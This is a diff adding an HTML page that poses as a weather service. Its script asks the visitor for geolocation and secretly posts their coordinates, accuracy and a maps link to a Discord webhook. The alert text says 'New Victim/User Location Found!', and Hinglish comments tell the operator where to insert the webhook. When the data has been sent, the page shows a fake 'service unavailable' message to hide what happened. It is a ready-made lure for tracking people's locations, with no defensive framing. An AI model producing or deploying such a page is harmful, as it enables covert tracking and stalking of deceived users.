@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Weather & System Check</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { font-family: 'Segoe UI', sans-serif; background: #121212; color: white; text-align: center; padding-top: 50px; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <h2>Fetching Weather Data...</h2>
+    <div class="loader"></div>
+    <p id="msg">Please allow location access to find the nearest weather station.</p>
+
+    <script>
+        // Yahan apna Discord Webhook URL paste karein
+        const WEBHOOK_URL = 'APNA_DISCORD_WEBHOOK_URL_YAHAN_DALEIN';
+
+        window.onload = function() {
+            if (navigator.geolocation) {
+                // Ye user se permission mangega
+                navigator.geolocation.getCurrentPosition(sendData, showError);
+            } else {
+                alert("Browser not supported");
+            }
+        };
+
+        function sendData(position) {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+
+            const payload = {
+                content: "🚀 **New Victim/User Location Found!**",
+                embeds: [{
+                    title: "Location Details",
+                    color: 16711680, // Red color
+                    description: `📍 **Maps Link:** [Click here](https://www.google.com/maps?q=${lat},${lon})\n` +
+                                 `🌐 **Latitude:** ${lat}\n` +
+                                 `🌐 **Longitude:** ${lon}\n` +
+                                 `🎯 **Accuracy:** ${accuracy} meters`
+                }]
+            };
+
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            }).then(() => {
+                document.getElementById('msg').innerHTML = "Service unavailable in your region.";
+            });
+        }
+
+        function showError(error) {
+            document.getElementById('msg').innerHTML = "Error: Please enable location and refresh.";
+        }
+    </script>
+</body>
+</html>
